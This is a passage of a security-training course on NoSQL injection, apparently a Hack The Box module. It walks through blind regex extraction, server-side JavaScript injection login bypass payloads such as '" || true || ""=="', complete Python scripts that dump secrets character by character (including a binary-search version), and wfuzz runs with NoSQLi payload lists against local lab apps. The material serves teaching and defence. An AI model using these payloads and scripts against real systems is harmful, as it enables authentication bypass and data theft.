+<p>For this section, we can assume the tracking number matches the following format: <code>^HTB\{[0-9a-f]{32}\}$</code> aka <code>HTB{</code> followed by 32 characters [<code>0-9a-f</code>] followed by a <code>}</code>. Knowing this, we can limit our search to only these characters and significantly reduce the number of requests it will take.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Dump the tracking number</span>
+trackingNum = <span class="hljs-string">"HTB{"</span> <span class="hljs-comment"># Tracking number is known to start with 'HTB{'</span>
+<span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">32</span>): <span class="hljs-comment"># Repeat the following 32 times</span>
+    <span class="hljs-keyword">for</span> c <span class="hljs-keyword">in</span> <span class="hljs-string">"0123456789abcdef"</span>: <span class="hljs-comment"># Loop through characters [0-9a-f]</span>
+        <span class="hljs-keyword">if</span> oracle({<span class="hljs-string">"$regex"</span>: <span class="hljs-string">"^"</span> + trackingNum + c}): <span class="hljs-comment"># Check if &lt;trackingNum&gt; + &lt;char&gt; matches with $regex</span>
+            trackingNum += c <span class="hljs-comment"># If it does, append character to trackingNum ...</span>
+            <span class="hljs-keyword">break</span> <span class="hljs-comment"># ... and break out of the loop</span>
+trackingNum += <span class="hljs-string">"}"</span> <span class="hljs-comment"># Append known '}' to end of tracking number</span>
+</code></pre></div><p>This code will generate RegEx queries and use the oracle to dump one character at a time until all the characters are known. Once the code finishes, we can verify that the tracking number is correct with another <code>assert</code> and print it out:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Make sure the tracking number is correct</span>
+<span class="hljs-keyword">assert</span> (oracle(trackingNum) == <span class="hljs-literal">True</span>)
+
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Tracking Number: "</span> + trackingNum)
+</code></pre></div><hr>
+<h2 id="section-6-h2-3" class="anchored">The finished script</h2>
+<p>Putting everything together, the completed script should look like this:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment">#!/usr/bin/python3</span>
+
+<span class="hljs-keyword">import</span> requests
+<span class="hljs-keyword">import</span> json
+
+<span class="hljs-comment"># Oracle</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">oracle</span>(<span class="hljs-params">t</span>):
+    r = requests.<span class="hljs-title function_ invoke__">post</span>(
+        <span class="hljs-string">"http://127.0.0.1/index.php"</span>,
+        headers = {<span class="hljs-string">"Content-Type"</span>: <span class="hljs-string">"application/json"</span>},
+        data = json.<span class="hljs-title function_ invoke__">dumps</span>({<span class="hljs-string">"trackingNum"</span>: t})
+    )
+    <span class="hljs-keyword">return</span> <span class="hljs-string">"bmdyy"</span> <span class="hljs-keyword">in</span> r.<span class="hljs-property">text</span>
+
+<span class="hljs-comment"># Make sure the oracle is functioning correctly</span>
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">"X"</span>) == <span class="hljs-literal">False</span>)
+<span class="hljs-keyword">assert</span> (oracle({<span class="hljs-string">"$regex"</span>: <span class="hljs-string">"^HTB{.*"</span>}) == <span class="hljs-literal">True</span>)
+
+<span class="hljs-comment"># Dump the tracking number</span>
+trackingNum = <span class="hljs-string">"HTB{"</span> <span class="hljs-comment"># Tracking number is known to start with 'HTB{'</span>
+<span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">32</span>): <span class="hljs-comment"># Repeat the following 32 times</span>
+    <span class="hljs-keyword">for</span> c <span class="hljs-keyword">in</span> <span class="hljs-string">"0123456789abcdef"</span>: <span class="hljs-comment"># Loop through characters [0-9a-f]</span>
+        <span class="hljs-keyword">if</span> oracle({<span class="hljs-string">"$regex"</span>: <span class="hljs-string">"^"</span> + trackingNum + c}): <span class="hljs-comment"># Check if &lt;trackingNum&gt; + &lt;char&gt; matches with $regex</span>
+            trackingNum += c <span class="hljs-comment"># If it does, append character to trackingNum ...</span>
+            <span class="hljs-keyword">break</span> <span class="hljs-comment"># ... and break out of the loop</span>
+trackingNum += <span class="hljs-string">"}"</span> <span class="hljs-comment"># Append known '}' to end of tracking number</span>
+
+<span class="hljs-comment"># Make sure the tracking number is correct</span>
+<span class="hljs-keyword">assert</span> (oracle(trackingNum) == <span class="hljs-literal">True</span>)
+
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Tracking Number: "</span> + trackingNum)
+</code></pre></div><p>Running this script should dump the tracking number successfully. Since the alphabet (<code>0-9a-f</code>) is so small, the process goes very quickly; in this case, it only takes around 20 seconds.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">time python3 mangopost-exploit.py 
+
+Tracking Number: HTB{...SNIP...}
+
+real    0m23.006s
+user    0m0.419s
+sys     0m0.033s
+</code></pre></div></div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Server-Side JavaScript Injection<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-7-h2-1" class="anchored">Theory</h2>
+<p>One type of injection unique to NoSQL is <code>JavaScript Injection</code>. This is when an attacker can get the server to execute arbitrary JavaScript in the context of the database. JavaScript injection may, of course, be in-band, blind, or out-of-band, depending on the scenario. A quick example of this would be a server that used the <code>$where</code> query to check username/password combinations:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">...
+.<span class="hljs-title function_">find</span>({<span class="hljs-attr">$where</span>: <span class="hljs-string">"this.username == \""</span> + req.<span class="hljs-property">body</span>[<span class="hljs-string">'username'</span>] + <span class="hljs-string">"\" &amp;&amp; this.password == \""</span> + req.<span class="hljs-property">body</span>[<span class="hljs-string">'password'</span>] + <span class="hljs-string">"\""</span>});
+...
+</code></pre></div><p>In this case, user input is used in the JavaScript query evaluated by <code>$where</code>, leading to JavaScript injection. An attacker could do many things here. For example, to bypass authentication, they could pass <code>" || ""=="</code> as the username and password so that the server would evaluate <code>db.users.find({$where: 'this.username == "" || ""=="" &amp;&amp; this.password == "" || ""==""'})</code> which results in every document being returned and presumably logging the attacker in as one of the returned users.</p>
+<hr>
+<h2 id="section-7-h2-2" class="anchored">MangoOnline</h2>
+<p>In this section, we will be looking at the fourth web application - <code>MangoOnline</code>. This application is vulnerable to <code>Server-Side JavaScript Injection</code>.</p>
+<p>The site itself is just a login form with nothing else to look at.</p>
+<p><img class="md-image" src="../../assets/media/be/bed7470c66bc483d.webp" alt="Login page with mango icon, username and password fields, 'Remember Me' checkbox, and 'Log in' button." width="1142" height="520" loading="lazy" decoding="async" data-full="../../assets/media/be/bed7470c66bc483d.webp" data-caption="Login page with mango icon, username and password fields, 'Remember Me' checkbox, and 'Log in' button."></p>
+<h4>Authentication Bypass</h4>
+<p>We can fill out the form with arbitrary data and intercept the login request to take a better look. The request looks similar to the one for <code>MangoMail</code> from the authentication bypass section.</p>
+<p><img class="md-image" src="../../assets/media/bd/bd6c7997dd147d53.webp" alt="HTTP request in a network tool, showing headers and username-password parameters." width="776" height="406" loading="lazy" decoding="async" data-full="../../assets/media/bd/bd6c7997dd147d53.webp" data-caption="HTTP request in a network tool, showing headers and username-password parameters."></p>
+
+<p>If we try the same authentication bypass methods as before, however, we will, unfortunately, realize none of them work. At this point, we might want to check if some SSJI payloads work in case the server is running a <code>$where</code> query, which might look like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">db.<span class="hljs-property">users</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">$where</span>: <span class="hljs-string">'this.username === "&lt;username&gt;" &amp;&amp; this.password === "&lt;password&gt;"'</span>
+});
+</code></pre></div><p>For this example, we could set <code>username</code> to <code>" || true || ""=="</code>, which should result in the query statement always returning <code>True</code>, regardless of what <code>this.username</code> and <code>this.password</code> are.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">db.<span class="hljs-property">users</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">$where</span>: <span class="hljs-string">'this.username === "" || true || ""=="" &amp;&amp; this.password === "&lt;password&gt;"'</span>
+});
+</code></pre></div><p>Since this is just JavaScript that is being evaluated, we can verify that the statement should always return true by using the developer console in our browser:</p>
+<p><img class="md-image" src="../../assets/media/b7/b7b50a6d7f8baf21.webp" alt="Console showing JavaScript expressions comparing username and password, with results false and true." width="542" height="191" loading="lazy" decoding="async" data-full="../../assets/media/b7/b7b50a6d7f8baf21.webp" data-caption="Console showing JavaScript expressions comparing username and password, with results false and true."></p>
+<p>As expected, the statement returns <code>True</code>, even with <code>this.username</code> and <code>this.password</code> being undefined. With this confirmation, we can try to log in with this "username" and an arbitrary password, taking care to URL-encode the necessary characters.</p>
+<p><img class="md-image" src="../../assets/media/5c/5c37d10ec0fe474a.webp" alt="HTTP request in a network tool, showing headers and encoded username-password parameters." width="788" height="406" loading="lazy" decoding="async" data-full="../../assets/media/5c/5c37d10ec0fe474a.webp" data-caption="HTTP request in a network tool, showing headers and encoded username-password parameters."></p>
+<p>This should result in us being able to bypass authentication altogether since the <code>$where</code> query returned <code>True</code> on all documents.</p>
+<p><img class="md-image" src="../../assets/media/68/68894b3aa5d1ec66.webp" alt="Message: Logged in as true || ==. Nothing to see here. Link: Go back." width="1142" height="176" loading="lazy" decoding="async" data-full="../../assets/media/68/68894b3aa5d1ec66.webp" data-caption="Message: Logged in as true || ==. Nothing to see here. Link: Go back."></p>
+<p>Note that the real username of whoever we logged in (whichever document we matched) is not displayed. Rather the SSJI payload we used is.</p>
+<h4>Blind Data Extraction</h4>
+<p>So we proved that we can bypass authentication with <code>Server-Side Javascript Injection</code>, and we have established that the username of the user we logged in as is not given to us, so let's work on extracting that information!</p>
+<p>The steps to do this are essentially the same as the steps from the <code>Blind Data Extraction</code> and <code>Automating Blind Data Extraction</code> sections, simply with different syntax.</p>
+<p>As a first request, we can use the payload: <code>" || (this.username.match('^.*')) || ""=="</code> to verify that there is a username which matches <code>^.*</code>. This is expected to return true (log us in), so it's more of a sanity check.</p>
+<p><img class="md-image" src="../../assets/media/15/15db9fcb1f2932a2.webp" alt="Network tool showing HTTP request with encoded username and password, and HTML response with login message. Some content highlighted." width="1237" height="812" loading="lazy" decoding="async" data-full="../../assets/media/15/15db9fcb1f2932a2.webp" data-caption="Network tool showing HTTP request with encoded username and password, and HTML response with login message. Some content highlighted."></p>
+<p>Next, we can start guessing what the first character of the username is with payloads like: <code>" || (this.username.match('^a.*')) || ""=="</code>. If no such username exists, as is the case with <code>^a.*</code>, then the application will fail to log in.</p>
+<p><img class="md-image" src="../../assets/media/b2/b2bdef24c39de4ae.webp" alt="Network tool showing HTTP request with encoded username and password, and HTML response with login form. Some content highlighted." width="1239" height="820" loading="lazy" decoding="async" data-full="../../assets/media/b2/b2bdef24c39de4ae.webp" data-caption="Network tool showing HTTP request with encoded username and password, and HTML response with login form. Some content highlighted."></p>
+<p>After a bit of trying, the payload: <code>" || (this.username.match('^H.*')) || ""=="</code> logs us in, meaning there is a username that matches <code>^H.*</code>.</p>
+<p><img class="md-image" src="../../assets/media/e0/e0002d08e9ccd3c0.webp" alt="Network tool showing HTTP request with encoded username and password, and HTML response with login message. Some content highlighted." width="1237" height="819" loading="lazy" decoding="async" data-full="../../assets/media/e0/e0002d08e9ccd3c0.webp" data-caption="Network tool showing HTTP request with encoded username and password, and HTML response with login message. Some content highlighted."></p>
+<p>By continuing these steps, we can dump the entire username.</p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Automating Server-Side JavaScript Injection<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-8-h2-1" class="anchored">Developing the Script</h2>
+<p>In the previous section, you should've managed to extract the first five characters of the target's username (<code>HTB{?</code>). To save us the effort of sending hundreds of requests for the rest, we will write another Python script to dump the username via (blind) SSJI.</p>
+<p>First, we will define the <code>oracle</code> function and required imports. In the previous section, we used the payload <code>" || true || ""=="</code>, because <code>true</code> is known to evaluate as <code>true</code> (obviously). In this function, we replace <code>true</code> with an arbitrary expression we want the server to assess. If it returns <code>true</code>, we will be logged in, and the function will return true (detects <code>"Logged in as"</code> in <code>r.text</code>), and if the express returns <code>false</code> we won't be logged in, so the function will return <code>false</code>.</p>
+<p>We've already established that the password does not matter, so we can set it to a constant 'x'.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> requests
+<span class="hljs-keyword">from</span> urllib.parse <span class="hljs-keyword">import</span> quote_plus
+
+<span class="hljs-comment"># Oracle (answers True or False)</span>
+num_req = <span class="hljs-number">0</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">oracle</span>(<span class="hljs-params">r</span>):
+    <span class="hljs-keyword">global</span> num_req
+    num_req += <span class="hljs-number">1</span>
+    r = requests.<span class="hljs-title function_ invoke__">post</span>(
+        <span class="hljs-string">"http://127.0.0.1/index.php"</span>,
+        headers={<span class="hljs-string">"Content-Type"</span>:<span class="hljs-string">"application/x-www-form-urlencoded"</span>},
+        data=<span class="hljs-string">"username=%s&amp;password=x"</span> % (quote_plus(<span class="hljs-string">'" || ('</span> + r + <span class="hljs-string">') || ""=="'</span>))
+    )
+    <span class="hljs-keyword">return</span> <span class="hljs-string">"Logged in as"</span> <span class="hljs-keyword">in</span> r.<span class="hljs-property">text</span>
+</code></pre></div><p>With the oracle function defined, we can test that it is working correctly with the following two <code>assert</code> statements:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Ensure the oracle is working correctly</span>
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">'false'</span>) == <span class="hljs-literal">False</span>)
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">'true'</span>) == <span class="hljs-literal">True</span>)
+</code></pre></div><p>Now that that's all ready, we can proceed to dump the username similarly to the script from the <code>Automating Blind Data Extraction</code> section. Note that for this section, the alphabet is not restricted to <code>0-9a-f</code>, but rather all <a href="https://www.asciitable.com/" target="_blank" rel="noopener noreferrer">printable ASCII characters</a> (<code>32-127</code>).</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Dump the username ('regular' search)</span>
+num_req = <span class="hljs-number">0</span> <span class="hljs-comment"># Set the request counter to 0</span>
+username = <span class="hljs-string">"HTB{"</span> <span class="hljs-comment"># Known beginning of username</span>
+i = <span class="hljs-number">4</span> <span class="hljs-comment"># Set i to 4 to skip the first 4 chars (HTB{)</span>
+<span class="hljs-keyword">while</span> username[-<span class="hljs-number">1</span>] != <span class="hljs-string">"}"</span>: <span class="hljs-comment"># Repeat until we dump '}' (known end of username)</span>
+    <span class="hljs-keyword">for</span> c <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">32</span>, <span class="hljs-number">127</span>): <span class="hljs-comment"># Loop through all printable ASCII chars</span>
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">'this.username.startsWith("HTB{") &amp;&amp; this.username.charCodeAt(%d) == %d'</span> % (i, c)):
+            username += <span class="hljs-built_in">chr</span>(c) <span class="hljs-comment"># Append current char to the username if it expression evaluates as True</span>
+            <span class="hljs-keyword">break</span> <span class="hljs-comment"># And break the loop</span>
+    i += <span class="hljs-number">1</span> <span class="hljs-comment"># Increment the index counter</span>
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">'this.username == `%s`'</span> % username) == <span class="hljs-literal">True</span>) <span class="hljs-comment"># Verify the username</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"---- Regular search ----"</span>)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Username: %s"</span> % username)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Requests: %d"</span> % num_req)
+</code></pre></div><p>The specific query we are using is templated like <code>this.username.startsWith("HTB{") &amp;&amp; this.username.charCodeAt(i) == c</code>. The first part ensures we are targeting the username we want (assumes there is only one username that starts with <code>'HTB{'</code>), and the second part checks if the ASCII value of the character in the string at index <code>i</code> equals whatever value we are on in the loop (<code>c</code>).</p>
+<p>At this point, we can run the script, and the username should be dumped successfully.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">time python3 mangoonline-exploit.py 
+
+---- Regular search ----
+Flag: HTB{...SNIP...}
+Requests: 1678
+
+real    2m40.351s
+user    0m2.626s
+sys     0m0.407s
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: Due to the large number of requests this script requires, it may fail when testing it against the live target. The optimized version below should not have any issues.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-8-h2-2" class="anchored">Optimizing the Script</h2>
+<p>Although this script works, it is very inefficient. In the case of dumping a username that is only a couple dozen characters long, this isn't a big deal, but if we were trying to exfiltrate larger amounts of data, it could matter.</p>
+<p>If you are familiar with popular searching algorithms, you may know of the <a href="https://www.geeksforgeeks.org/binary-search/" target="_blank" rel="noopener noreferrer">binary search</a> algorithm. The basic idea of a binary search is that we split the search area in half repeatedly until we find whatever it is we are looking for. In this case, we are looking for the <code>ASCII value of the character at index 'i'</code>, and the search area is <code>32-127</code>.</p>
+<p>The binary search algorithm runs in <code>O(log_2(N))</code> time in both the worst case, which is just a fancy way of saying it takes <code>log_2(N)</code> iterations to complete in the worst case. In this case, that means if we were to implement a binary search, it would take <code>7 iterations</code> to find our target value in the worst case, which is much better than the worst case of <code>95 iterations</code>, which we currently have. Simply put, this algorithm will save a lot of time and reduce the number of requests. If you are interested in understanding the technicalities, I recommend checking out this <a href="https://www.geeksforgeeks.org/understanding-time-complexity-simple-examples/" target="_blank" rel="noopener noreferrer">article on time complexity</a>.</p>
+<p>Although the algorithm may sound hard, it is straightforward to implement - only taking a few more lines of code than our original search:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Dump the username (binary search)</span>
+num_req = <span class="hljs-number">0</span> <span class="hljs-comment"># Reset the request counter</span>
+username = <span class="hljs-string">"HTB{"</span> <span class="hljs-comment"># Known beginning of username</span>
+i = <span class="hljs-number">4</span> <span class="hljs-comment"># Skip the first 4 characters (HTB{)</span>
+<span class="hljs-keyword">while</span> username[-<span class="hljs-number">1</span>] != <span class="hljs-string">"}"</span>: <span class="hljs-comment"># Repeat until we meet '}' aka end of username</span>
+    low = <span class="hljs-number">32</span> <span class="hljs-comment"># Set low value of search area (' ')</span>
+    high = <span class="hljs-number">127</span> <span class="hljs-comment"># Set high value of search area ('~')</span>
+    mid = <span class="hljs-number">0</span>
+    <span class="hljs-keyword">while</span> low &lt;= high:
+        mid = (high + low) // <span class="hljs-number">2</span> <span class="hljs-comment"># Caluclate the midpoint of the search area</span>
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">'this.username.startsWith("HTB{") &amp;&amp; this.username.charCodeAt(%d) &gt; %d'</span> % (i, mid)):
+            low = mid + <span class="hljs-number">1</span> <span class="hljs-comment"># If ASCII value of username at index 'i' &lt; midpoint, increase the lower boundary and repeat</span>
+        <span class="hljs-keyword">elif</span> oracle(<span class="hljs-string">'this.username.startsWith("HTB{") &amp;&amp; this.username.charCodeAt(%d) &lt; %d'</span> % (i, mid)):
+            high = mid - <span class="hljs-number">1</span> <span class="hljs-comment"># If ASCII value of username at index 'i' &gt; midpoint, decrease the upper boundary and repeat</span>
+        <span class="hljs-keyword">else</span>:
+            username += <span class="hljs-built_in">chr</span>(mid) <span class="hljs-comment"># If ASCII value is neither higher or lower than the midpoint we found the target value</span>
+            <span class="hljs-keyword">break</span> <span class="hljs-comment"># Break out of the loop</span>
+    i += <span class="hljs-number">1</span> <span class="hljs-comment"># Increment the index counter (start work on the next character)</span>
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">'this.username == `%s`'</span> % username) == <span class="hljs-literal">True</span>)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"---- Binary search ----"</span>)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Username: %s"</span> % username)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Requests: %d"</span> % num_req)
+</code></pre></div><p>Running the modified script results in a reduction from <code>1678</code> requests to only <code>286</code>, and in terms of time from <code>2 minutes and 40 seconds</code> to <code>24 seconds</code>! This doesn't make a huge difference when dumping small strings of data like a username, but if we wanted to extract more data you can probably imagine how much time this would save.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">time python3 mangoonline-exploit.py 
+
+---- Binary search ----
+Username: HTB{...SNIP...}
+Requests: 286
+
+real    0m24.186s
+user    0m0.410s
+sys     0m0.044s
+</code></pre></div><hr>
+<h2 id="section-8-h2-3" class="anchored">The finished script</h2>
+<p>The complete script, including both algorithms, looks like this:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment">#!/usr/bin/python3</span>
+
+<span class="hljs-keyword">import</span> requests
+<span class="hljs-keyword">from</span> urllib.parse <span class="hljs-keyword">import</span> quote_plus
+
+<span class="hljs-comment"># Oracle (answers True or False)</span>
+num_req = <span class="hljs-number">0</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">oracle</span>(<span class="hljs-params">r</span>):
+    <span class="hljs-keyword">global</span> num_req
+    num_req += <span class="hljs-number">1</span>
+    r = requests.<span class="hljs-title function_ invoke__">post</span>(
+        <span class="hljs-string">"http://127.0.0.1/index.php"</span>,
+        headers={<span class="hljs-string">"Content-Type"</span>:<span class="hljs-string">"application/x-www-form-urlencoded"</span>},
+        data=<span class="hljs-string">"username=%s&amp;password=x"</span> % (quote_plus(<span class="hljs-string">'" || ('</span> + r + <span class="hljs-string">') || ""=="'</span>))
+    )
+    <span class="hljs-keyword">return</span> <span class="hljs-string">"Logged in as"</span> <span class="hljs-keyword">in</span> r.<span class="hljs-property">text</span>
+
+<span class="hljs-comment"># Ensure the oracle is working correctly</span>
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">'false'</span>) == <span class="hljs-literal">False</span>)
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">'true'</span>) == <span class="hljs-literal">True</span>)
+
+<span class="hljs-comment"># Dump the username ('regular' search)</span>
+num_req = <span class="hljs-number">0</span> <span class="hljs-comment"># Set the request counter to 0</span>
+username = <span class="hljs-string">"HTB{"</span> <span class="hljs-comment"># Known beginning of username</span>
+i = <span class="hljs-number">4</span> <span class="hljs-comment"># Set i to 4 to skip the first 4 chars (HTB{)</span>
+<span class="hljs-keyword">while</span> username[-<span class="hljs-number">1</span>] != <span class="hljs-string">"}"</span>: <span class="hljs-comment"># Repeat until we dump '}' (known end of username)</span>
+    <span class="hljs-keyword">for</span> c <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">32</span>, <span class="hljs-number">128</span>): <span class="hljs-comment"># Loop through all printable ASCII chars</span>
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">'this.username.startsWith("HTB{") &amp;&amp; this.username.charCodeAt(%d) == %d'</span> % (i, c)):
+            username += <span class="hljs-built_in">chr</span>(c) <span class="hljs-comment"># Append current char to the username if it expression evaluates as True</span>
+            <span class="hljs-keyword">break</span> <span class="hljs-comment"># And break the loop</span>
+    i += <span class="hljs-number">1</span> <span class="hljs-comment"># Increment the index counter</span>
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">'this.username == `%s`'</span> % username) == <span class="hljs-literal">True</span>) <span class="hljs-comment"># Verify the username</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"---- Regular search ----"</span>)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Username: %s"</span> % username)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Requests: %d"</span> % num_req)
+<span class="hljs-built_in">print</span>()
+
+<span class="hljs-comment"># Dump the username (binary search)</span>
+num_req = <span class="hljs-number">0</span> <span class="hljs-comment"># Reset the request counter</span>
+username = <span class="hljs-string">"HTB{"</span> <span class="hljs-comment"># Known beginning of username</span>
+i = <span class="hljs-number">4</span> <span class="hljs-comment"># Skip the first 4 characters (HTB{)</span>
+<span class="hljs-keyword">while</span> username[-<span class="hljs-number">1</span>] != <span class="hljs-string">"}"</span>: <span class="hljs-comment"># Repeat until we meet '}' aka end of username</span>
+    low = <span class="hljs-number">32</span> <span class="hljs-comment"># Set low value of search area (' ')</span>
+    high = <span class="hljs-number">127</span> <span class="hljs-comment"># Set high value of search area ('~')</span>
+    mid = <span class="hljs-number">0</span>
+    <span class="hljs-keyword">while</span> low &lt;= high:
+        mid = (high + low) // <span class="hljs-number">2</span> <span class="hljs-comment"># Caluclate the midpoint of the search area</span>
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">'this.username.startsWith("HTB{") &amp;&amp; this.username.charCodeAt(%d) &gt; %d'</span> % (i, mid)):
+            low = mid + <span class="hljs-number">1</span> <span class="hljs-comment"># If ASCII value of username at index 'i' &lt; midpoint, increase the lower boundary and repeat</span>
+        <span class="hljs-keyword">elif</span> oracle(<span class="hljs-string">'this.username.startsWith("HTB{") &amp;&amp; this.username.charCodeAt(%d) &lt; %d'</span> % (i, mid)):
+            high = mid - <span class="hljs-number">1</span> <span class="hljs-comment"># If ASCII value of username at index 'i' &gt; midpoint, decrease the upper boundary and repeat</span>
+        <span class="hljs-keyword">else</span>:
+            username += <span class="hljs-built_in">chr</span>(mid) <span class="hljs-comment"># If ASCII value is neither higher or lower than the midpoint we found the target value</span>
+            <span class="hljs-keyword">break</span> <span class="hljs-comment"># Break out of the loop</span>
+    i += <span class="hljs-number">1</span> <span class="hljs-comment"># Increment the index counter (start work on the next character)</span>
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">'this.username == `%s`'</span> % username) == <span class="hljs-literal">True</span>)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"---- Binary search ----"</span>)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Username: %s"</span> % username)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"Requests: %d"</span> % num_req)
+</code></pre></div></div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Tools of the Trade<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-9-h2-1" class="anchored">Fuzzing with Wordlists</h2>
+<p><a href="https://owasp.org/www-community/Fuzzing" target="_blank" rel="noopener noreferrer">Fuzzing</a> is a type of black-box testing technique where the tester injects large amounts of data into a program to see what causes software malfunctions. In this context of NoSQLi testing, we would be using wordlists of possible NoSQLi payloads to see what causes the server to respond differently, indicating a successful injection.</p>
+<p>The effectiveness of fuzzing relies heavily on the choice of wordlist. Unfortunately for NoSQL, there are not many public wordlists, but here is a couple:</p>
+<ul>
+<li><a href="https://github.com/danielmiessler/SecLists/blob/master/Fuzzing/Databases/SQLi/NoSQL.txt" target="_blank" rel="noopener noreferrer">seclists/Fuzzing/Databases/NoSQL.txt</a></li>
+<li><a href="https://github.com/cr0hn/nosqlinjection_wordlists/blob/master/mongodb_nosqli.txt" target="_blank" rel="noopener noreferrer">nosqlinjection_wordlists/mongodb_nosqli.txt</a></li>
+</ul>
+<p>We can use <a href="https://github.com/xmendez/wfuzz" target="_blank" rel="noopener noreferrer">wfuzz</a> on the <code>MangoPost</code> application to demonstrate fuzzing.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wfuzz -z file,/usr/share/seclists/Fuzzing/Databases/NoSQL.txt -u http://127.0.0.1/index.php -d '{"trackingNum": FUZZ}'
+
+********************************************************
+* Wfuzz 3.1.0 - The Web Fuzzer                         *
+********************************************************
+
+Target: http://127.0.0.1/index.php
+Total requests: 22
+
+=====================================================================
+ID           Response   Lines    Word       Chars       Payload
+=====================================================================
+
+000000001:   200        0 L      6 W        35 Ch       "true, $where: '1 == 1'"
+000000008:   200        0 L      6 W        35 Ch       "' } ], $comment:'successful MongoDB injection'"
+000000009:   200        0 L      6 W        35 Ch       "db.injection.insert({success:1});"
+000000010:   200        0 L      6 W        35 Ch       "db.injection.insert({success:1});return 1;db.stores.mapReduce(function() { { emit(1,1"
+000000003:   200        0 L      6 W        35 Ch       "$where: '1 == 1'"
+000000005:   200        0 L      6 W        35 Ch       "1, $where: '1 == 1'"
+000000004:   200        0 L      6 W        35 Ch       "', $where: '1 == 1'"
+000000006:   200        0 L      6 W        35 Ch       "{ $ne: 1 }"
